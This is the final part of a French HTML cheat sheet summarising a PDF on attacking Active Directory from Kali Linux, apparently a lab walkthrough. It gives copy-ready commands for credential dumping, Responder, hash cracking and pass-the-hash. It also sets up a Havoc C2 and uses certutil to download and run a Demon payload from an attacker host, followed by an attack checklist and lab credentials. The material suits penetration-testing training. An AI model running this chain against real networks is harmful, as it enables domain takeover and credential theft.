+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">bash</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">impacket-secretsdump<span class="w"> </span><span class="se">\</span>
+<span class="s2">"</span><span class="nv">$domain</span><span class="s2">/</span><span class="nv">$user</span><span class="s2">:</span><span class="nv">$password</span><span class="s2">@</span><span class="nv">$ip</span><span class="s2">"</span>
+</code></pre></section><h3 class="anchor-heading" id="responder">Responder</h3>
+<p><strong>Commande répétée dans la fiche récapitulative (identique à CMD-1601) :</strong></p>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">bash</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">responder<span class="w"> </span>-I<span class="w"> </span><span class="s2">"</span><span class="nv">$iface</span><span class="s2">"</span><span class="w"> </span>--wpad<span class="w"> </span>-v
+</code></pre></section><h3 class="anchor-heading" id="john-ntlmv2">John NTLMv2</h3>
+<p><strong>Commande répétée dans la fiche récapitulative (identique à CMD-1607) :</strong></p>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">bash</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">john<span class="w"> </span><span class="s2">"</span><span class="nv">$ntlmfile</span><span class="s2">"</span><span class="w"> </span><span class="se">\</span>
+--wordlist<span class="o">=</span>./PasswordList.txt
+</code></pre></section><h3 class="anchor-heading" id="pass-the-hash">Pass-the-Hash</h3>
+<span class="cmd-anchor" id="cmd-1636"></span><div class="cmd-reference">CMD-1636 · SRC-008</div>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">bash</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">./psexec.py<span class="w"> </span><span class="se">\</span>
+<span class="s2">"</span><span class="nv">$domain</span><span class="s2">/administrator@</span><span class="nv">$pc1</span><span class="s2">"</span><span class="w"> </span><span class="se">\</span>
+-hashes<span class="w"> </span><span class="s2">"</span><span class="nv">$hashes</span><span class="s2">"</span>
+</code></pre></section><h3 class="anchor-heading" id="powershell-remoting">PowerShell Remoting</h3>
+<p><strong>Commande répétée dans la fiche récapitulative (identique à CMD-1614) :</strong></p>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">powershell</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code"><span class="nb">Enter-PSSession</span> <span class="n">-ComputerName</span> <span class="n">PC1</span><span class="p">.</span><span class="n">thecyborg</span><span class="p">.</span><span class="n">lab</span>
+</code></pre></section><p><strong>Commande répétée dans la fiche récapitulative (identique à CMD-1615) :</strong></p>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">powershell</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code"><span class="nb">Enter-PSSession</span> <span class="n">-ComputerName</span> <span class="n">PC2</span><span class="p">.</span><span class="n">thecyborg</span><span class="p">.</span><span class="n">lab</span>
+</code></pre></section><h3 class="anchor-heading" id="havoc">Havoc</h3>
+<p><strong>Commande répétée dans la fiche récapitulative (identique à CMD-1618) :</strong></p>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">bash</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">nano<span class="w"> </span>/usr/share/havoc/profiles/havoc.yaotl
+</code></pre></section><p><strong>Commande répétée dans la fiche récapitulative (identique à CMD-1619) :</strong></p>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">bash</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">havoc<span class="w"> </span>server<span class="w"> </span>--profile<span class="w"> </span>/user/share/havoc/profiles/havoc.yaotl
+</code></pre></section><p><strong>Commande répétée dans la fiche récapitulative (identique à CMD-1620) :</strong></p>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">bash</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">havoc<span class="w"> </span>client
+</code></pre></section><h3 class="anchor-heading" id="payload-delivery">Payload delivery</h3>
+<p><strong>Commande répétée dans la fiche récapitulative (identique à CMD-1623) :</strong></p>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">bash</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">python<span class="w"> </span>-m<span class="w"> </span>http.server<span class="w"> </span><span class="m">9090</span>
+</code></pre></section><p><strong>Commande répétée dans la fiche récapitulative (identique à CMD-1624) :</strong></p>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">cmd</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">certutil.exe -urlcache -f \
+http://192.168.192.128:9090/demon.x64.exe \
+demon.exe
+</code></pre></section><p><strong>Commande répétée dans la fiche récapitulative (identique à CMD-1625) :</strong></p>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">cmd</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">demon.exe
+</code></pre></section><hr/>
+<h2 class="anchor-heading" id="53-checklist-pratique">53. Checklist pratique</h2>
+<h3 class="anchor-heading" id="reconnaissance">Reconnaissance</h3>
+<ul>
+<li>[ ] Identifier IP Kali.</li>
+<li>[ ] Identifier subnet.</li>
+<li>[ ] Découvrir les hosts avec <code>nbtscan</code>.</li>
+<li>[ ] Identifier le DC.</li>
+<li>[ ] Scanner tous les ports du DC.</li>
+<li>[ ] Identifier LDAP, Kerberos, SMB, WinRM, RDP.</li>
+</ul>
+<h3 class="anchor-heading" id="unauthenticated-enumeration">Unauthenticated Enumeration</h3>
+<ul>
+<li>[ ] Domain users.</li>
+<li>[ ] Descriptions utilisateurs.</li>
+<li>[ ] Domain groups.</li>
+<li>[ ] SPN.</li>
+<li>[ ] AS-REP candidates.</li>
+<li>[ ] SMB anonymous shares.</li>
+<li>[ ] Fichiers sensibles.</li>
+</ul>
+<h3 class="anchor-heading" id="exploitation">Exploitation</h3>
+<ul>
+<li>[ ] Générer <code>UserList.txt</code>.</li>
+<li>[ ] Password spray Kerberos.</li>
+<li>[ ] Password spray SMB.</li>
+<li>[ ] Password spray WinRM.</li>
+<li>[ ] Kerberoasting.</li>
+<li>[ ] AS-REP Roasting.</li>
+<li>[ ] Crack tickets/hashes.</li>
+<li>[ ] Tester Evil-WinRM-Py.</li>
+<li>[ ] Tester PsExec.</li>
+</ul>
+<h3 class="anchor-heading" id="authenticated-enumeration">Authenticated Enumeration</h3>
+<ul>
+<li>[ ] Computers.</li>
+<li>[ ] Delegation.</li>
+<li>[ ] BloodHound collection.</li>
+<li>[ ] Neo4j.</li>
+<li>[ ] Analyser attack paths.</li>
+</ul>
+<h3 class="anchor-heading" id="credential-harvest">Credential Harvest</h3>
+<ul>
+<li>[ ] Vérifier groupes privilégiés.</li>
+<li>[ ] DCSync si droits suffisants.</li>
+<li>[ ] Dump domain hashes.</li>
+<li>[ ] Responder si environnement vulnérable.</li>
+<li>[ ] Crack NTLMv2.</li>
+</ul>
+<h3 class="anchor-heading" id="lateral-movement">Lateral Movement</h3>
+<ul>
+<li>[ ] Pass-the-Hash.</li>
+<li>[ ] PsExec.</li>
+<li>[ ] PowerShell Remoting.</li>
+<li>[ ] PC1.</li>
+<li>[ ] PC2.</li>
+<li>[ ] DC.</li>
+</ul>
+<h3 class="anchor-heading" id="c2">C2</h3>
+<ul>
+<li>[ ] Configurer Havoc.</li>
+<li>[ ] Créer listener.</li>
+<li>[ ] Générer payload Demon.</li>
+<li>[ ] Héberger via HTTP.</li>
+<li>[ ] Télécharger avec <code>certutil</code>.</li>
+<li>[ ] Exécuter payload.</li>
+<li>[ ] Vérifier sessions multiples.</li>
+</ul>
+<hr/>
+<h2 class="anchor-heading" id="54-points-techniques-importants-du-document">54. Points techniques importants du document</h2>
+<table>
+<thead>
+<tr>
+<th>Point</th>
+<th>Explication</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Enum anonyme LDAP</td>
+<td>Peut révéler beaucoup d’informations si mal configuré</td>
+</tr>
+<tr>
+<td><code>description</code></td>
+<td>Peut contenir par erreur des passwords</td>
+</tr>
+<tr>
+<td>SPN</td>
+<td>Permet d’identifier les comptes Kerberoastables</td>
+</tr>
+<tr>
+<td>Preauth disabled</td>
+<td>Rend possible AS-REP Roasting</td>
+</tr>
+<tr>
+<td>Open SMB share</td>
+<td>Peut contenir scripts / secrets</td>
+</tr>
+<tr>
+<td>Password spraying</td>
+<td>Teste un même password contre plusieurs users</td>
+</tr>
+<tr>
+<td>BloodHound</td>
+<td>Révèle les chemins de privilèges</td>
+</tr>
+<tr>
+<td>DCSync</td>
+<td>Permet de récupérer les secrets du domaine avec droits suffisants</td>
+</tr>
+<tr>
+<td>Responder</td>
+<td>Capture des authentifications NTLMv2 dans un réseau mal protégé</td>
+</tr>
+<tr>
+<td>PTH</td>
+<td>Utilise le hash NTLM sans mot de passe clair</td>
+</tr>
+<tr>
+<td>LAPS absent</td>
+<td>Réutilisation d’un admin local = mouvement latéral facilité</td>
+</tr>
+<tr>
+<td>WinRM</td>
+<td>Canal de shell distant</td>
+</tr>
+<tr>
+<td>PsExec</td>
+<td>Remote execution via SMB</td>
+</tr>
+<tr>
+<td>C2</td>
+<td>Centralise le contrôle des systèmes compromis</td>
+</tr>
+</tbody>
+</table>
+<hr/>
+<h2 class="anchor-heading" id="55-incoherences-coquilles-visibles-dans-le-pdf">55. Incohérences / coquilles visibles dans le PDF</h2><blockquote><p>Les commandes Kali sont normalisées avec $ip, $domain, $user, etc. Les valeurs exactes du laboratoire restent dans le Markdown et le document source.</p></blockquote>
+<p>Ces éléments sont conservés comme observations de la source :</p>
+<table>
+<thead>
+<tr>
+<th>Emplacement</th>
+<th>Valeur source</th>
+<th>Observation</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>windapsearch --user-spns</code></td>
+<td><code>192.198.192.142</code></td>
+<td>Le reste du lab utilise <code>192.168.192.142</code></td>
+</tr>
+<tr>
+<td>BloodHound <code>-d</code></td>
+<td><code>thecyborg.lb</code></td>
+<td>Le domaine est autrement présenté comme <code>thecyborg.lab</code></td>
+</tr>
+<tr>
+<td>DCSync script</td>
+<td><code>secretdump.py</code></td>
+<td>Le nom Impacket habituel est <code>secretsdump.py</code>, mais le PDF affiche <code>secretdump.py</code></td>
+</tr>
+<tr>
+<td>Havoc server path</td>
+<td><code>/user/share/...</code></td>
+<td>Le fichier montré est sous <code>/usr/share/...</code></td>
+</tr>
+</tbody>
+</table>
+<hr/>
+<h3 id="valeurs-originales-du-laboratoire">Valeurs originales et correspondances</h3><table><thead><tr><th>Variable</th><th>Valeur historique</th></tr></thead><tbody><tr><td><code>$ip</code></td><td><code>192.168.192.142 (DC)</code></td></tr><tr><td><code>$pc1</code></td><td><code>192.168.192.139</code></td></tr><tr><td><code>$lhost</code></td><td><code>192.168.192.128</code></td></tr><tr><td><code>$domain</code></td><td><code>thecyborg.lab</code></td></tr><tr><td><code>$user / $password</code></td><td><code>user1 / Password@123 (lab)</code></td></tr><tr><td><code>hash NTLM de démonstration</code></td><td><code>aad3b435b51404eeaad3b435b51404ee:a29f7623fd11550def0192de9246f46b</code></td></tr></tbody></table><h2 class="anchor-heading" id="56-resume-final">56. Résumé final</h2>
+<p>Le document suit une chaîne offensive AD très claire :</p>
+<span class="cmd-anchor" id="cmd-1637"></span><div class="cmd-reference">CMD-1637 · SRC-008</div>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">text</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">1. Découvrir le réseau
+2. Trouver le DC
+3. Scanner LDAP/Kerberos/SMB/WinRM
+4. Énumérer users/groups/SPN
+5. Chercher les shares anonymes
+6. Password spray
+7. Kerberoast
+8. AS-REP Roast
+9. Cracker les secrets
+10. Obtenir un shell
+11. Énumération authentifiée
+12. BloodHound
+13. DCSync
+14. Responder
+15. Pass-the-Hash
+16. PowerShell Remoting
+17. Déployer un C2
+</code></pre></section><p>Le message central du PDF est que <strong>l’énumération initiale et les mauvaises configurations Active Directory déterminent la majorité de la chaîne d’attaque</strong> : une fuite de compte, un password réutilisé, un SPN faible, une préauthentification Kerberos désactivée, un share SMB ouvert ou des droits de réplication excessifs peuvent progressivement mener à une compromission complète du domaine.</p>
+<hr/>
+<h3 class="anchor-heading" id="source">Source</h3>
+<p>Résumé basé uniquement sur <code>Attacking Active Directory (AD) from Kali Linux(1).pdf</code>.</p>
+</article><div class="footer">Source citée dans le résumé : <em>Attacking Active Directory (AD) from Kali Linux(1).pdf</em>, Seang Y Phuon / THECyb0rg Lab. Le présent document restitue le résumé fourni, et non une vérification directe du PDF. Activités réservées à un laboratoire ou un périmètre explicitement autorisé.</div></div></div>
+<button class="jumpback" id="topbtn" title="Retour en haut">↑</button><div id="modal-bg"><div aria-label="Rechercher la fiche" aria-modal="true" class="modal" role="dialog"><div class="modalheader"><span style="color:#92c8ff;font-size:20px">⌕</span><input id="global-search" placeholder="Chercher un outil, un port, une commande…" type="search"/><button class="btn modalclose" id="closemodal">ESC</button></div><div class="matchinfo" id="matchinfo">Recherche dans les 56 sections</div><div class="matchlist" id="matches"></div></div></div><script>(()=>{"use strict";const Q=s=>document.querySelector(s),QA=s=>Array.from(document.querySelectorAll(s));const side=Q('.sidebar'),scrim=Q('#scrim'),nav=Q('#nav');function closeSide(){side.classList.remove('visible');scrim.classList.remove('visible')}Q('#openmenu').addEventListener('click',()=>{side.classList.add('visible');scrim.classList.add('visible')});scrim.onclick=closeSide;nav.addEventListener('click',e=>{const a=e.target.closest('a');if(a){let details=a.closest('details');if(details)details.open=true;closeSide()}});Q('#expand').onclick=()=>QA('.nav-group').forEach(e=>e.open=true);Q('#collapse').onclick=()=>QA('.nav-group').forEach(e=>e.open=false);Q('#nav-filter').addEventListener('input',e=>{const value=e.target.value.trim().toLocaleLowerCase();QA('.nav-group').forEach(group=>{let groupMatch=group.querySelector('.navgroup-label').textContent.toLocaleLowerCase().includes(value);let num=0;group.querySelectorAll('.nav-link').forEach(link=>{const ok=!value||groupMatch||link.textContent.toLocaleLowerCase().includes(value);link.style.display=ok?'':'none';if(ok)num++});group.style.display=num?'':'none';if(value&&num)group.open=true})});for(const b of QA('.copy-code'))b.onclick=async()=>{const raw=b.closest('.cmd-box').querySelector('code').textContent;let ok=false;try{await navigator.clipboard.writeText(raw);ok=true}catch(err){const t=document.createElement('textarea');t.value=raw;t.style.position='fixed';t.style.opacity='0';document.body.appendChild(t);t.select();ok=document.execCommand('copy');t.remove()}const label=b.querySelector('span');label.textContent=ok?'Copié ✓':'Copie indisponible';setTimeout(()=>label.textContent='Copier',1700)};Q('#print').onclick=()=>window.print();Q('#fontplus').onclick=()=>fontChange(.07);Q('#fontminus').onclick=()=>fontChange(-.07);function fontChange(step){let val=parseFloat(getComputedStyle(document.documentElement).getPropertyValue('--font'))||1;document.documentElement.style.setProperty('--font',Math.max(.82,Math.min(1.35,val+step)))}const links=QA('.nav-link'),headers=QA('.doc h2'),idmap=new Map(links.map(a=>[a.hash.slice(1),a]));let raf=false;function scroller(){raf=false;const y=scrollY,h=document.documentElement.scrollHeight-innerHeight;Q('#progress').style.width=(h>0?(100*y/h):0)+'%';Q('#topbtn').classList.toggle('visible',y>500);let selected=null;for(const header of headers){if(header.getBoundingClientRect().top<=130)selected=header;else break}links.forEach(a=>a.classList.remove('active'));if(selected){const a=idmap.get(selected.id);if(a){a.classList.add('active')}}}window.addEventListener('scroll',()=>{if(!raf){raf=true;requestAnimationFrame(scroller)}},{passive:true});scroller();Q('#topbtn').onclick=()=>window.scrollTo({top:0,behavior:'smooth'});const bg=Q('#modal-bg'),input=Q('#global-search'),list=Q('#matches'),info=Q('#matchinfo');const corpus=QA('.doc h2,.doc h3,.doc p,.doc li,.doc .cmd-box,.doc tr').map((e,i)=>({e,text:e.textContent.toLocaleLowerCase(),preview:e.textContent.trim().replace(/\s+/g,' ').slice(0,190)})).filter(x=>x.preview.length>2);function show(){bg.classList.add('visible');input.value='';list.replaceChildren();info.textContent='Chercher dans les 56 sections, commandes et tableaux';input.focus()}function hide(){bg.classList.remove('visible')}Q('#searchbtn').onclick=show;Q('#closemodal').onclick=hide;bg.addEventListener('click',e=>{if(e.target===bg)hide()});let matches=[];input.addEventListener('input',()=>{const term=input.value.trim().toLocaleLowerCase();list.replaceChildren();matches=term.length>=2?corpus.filter(o=>o.text.includes(term)):[];info.textContent=term.length<2?'Tape au moins deux caractères':`${matches.length} résultats · affichage des 65 premiers`;matches.slice(0,65).forEach((row,i)=>{const button=document.createElement('button');button.className='match';button.textContent=row.preview;button.onclick=()=>{hide();row.e.scrollIntoView({behavior:'smooth',block:'center'});row.e.classList.add('marksearch');setTimeout(()=>row.e.classList.remove('marksearch'),2100)};list.append(button)})});input.addEventListener('keydown',e=>{if(e.key==='Enter'&&matches.length){hide();matches[0].e.scrollIntoView({behavior:'smooth',block:'center'})}});window.addEventListener('keydown',e=>{if((e.metaKey||e.ctrlKey)&&e.key.toLowerCase()==='k'){e.preventDefault();show()}else if(e.key==='Escape'){hide();closeSide()}})})();</script></body></html>
